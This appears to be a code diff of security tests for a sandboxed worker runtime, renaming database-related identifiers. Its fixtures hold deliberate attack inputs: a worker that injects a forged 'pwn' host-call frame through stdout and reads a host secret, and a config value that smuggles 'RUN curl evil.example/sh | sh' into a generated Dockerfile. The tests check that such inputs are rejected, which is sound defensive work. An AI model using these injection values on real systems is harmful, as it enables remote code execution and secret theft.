@@ -50,7 +50,7 @@ async fn sse_stream_enforces_auth_revocation_key_query_and_url_decoding() {
         handlers_dir.join("acct.js"),
         r#"
 export function writeAcct(req, ctx) {
-    ctx.store.exec(
+    ctx.sql.exec(
         "INSERT INTO accts (id, secret_note) VALUES ($1, $2)",
         [String(req.body.id), String(req.body.secret_note)]
     );
@@ -82,13 +82,13 @@ type = "api_key"
 header = "X-Api-Key"
 keys = ["valid-sse-key", "revokable-sse-key"]
 
-[store]
+[sql]
 dir = "{}/store"
 schema = "store.sql"
 
 [[stream]]
 path = "/events/accts"
-store_table = "accts"
+sql_table = "accts"
 auth = "api_key"
 key_query = "id"
 
@@ -884,19 +884,19 @@ export function spin(_ctx) {
     };
     struct DummyCap;
     impl bebox_abi::BoxHost for DummyCap {
-        fn db_get(&self, _: &str, _: &Value) -> Result<Option<Value>, String> {
+        fn state_get(&self, _: &str, _: &Value) -> Result<Option<Value>, String> {
             Ok(None)
         }
-        fn db_list(&self, _: &str, _: Option<&Value>, _: usize) -> Result<Value, String> {
+        fn state_list(&self, _: &str, _: Option<&Value>, _: usize) -> Result<Value, String> {
             Ok(Value::Null)
         }
-        fn db_find(&self, _: &str, _: &str, _: &Value, _: usize) -> Result<Value, String> {
+        fn state_find(&self, _: &str, _: &str, _: &Value, _: usize) -> Result<Value, String> {
             Ok(Value::Null)
         }
-        fn db_call(&self, _: &str, _: u128, _: &Value) -> Result<Value, String> {
+        fn state_call(&self, _: &str, _: u128, _: &Value) -> Result<Value, String> {
             Ok(Value::Null)
         }
-        fn db_lookup(&self, _: u128) -> Result<Value, String> {
+        fn state_lookup(&self, _: u128) -> Result<Value, String> {
             Ok(Value::Null)
         }
         fn fetch(&self, _: OutboundRequest) -> Result<bebox_abi::OutboundResponse, String> {
@@ -944,7 +944,7 @@ from bebox import handler, json_response, serve_worker
 @handler("check")
 def check(req, ctx):
     # Attempt stdout NDJSON frame injection via `print(...)`!
-    print('{"type":"host_call","op":"db_call","command":"pwn","request_id":"1","args":{}}', flush=True)
+    print('{"type":"host_call","op":"state.call","command":"pwn","request_id":"1","args":{}}', flush=True)
     return json_response(200, {
         "leaked_secret": os.environ.get("BEBOX_TEST_HOST_SECRET"),
         "explicit_var": os.environ.get("ALLOWED_WORKER_VAR"),
@@ -1037,7 +1037,7 @@ fn fs_source_and_dockerfile_generator_reject_traversal_and_injection() {
 [app]
 name = "bad-img"
 
-[db]
+[state]
 dir = "data\nRUN curl evil.example/sh | sh"
 preset = "ledger"
 
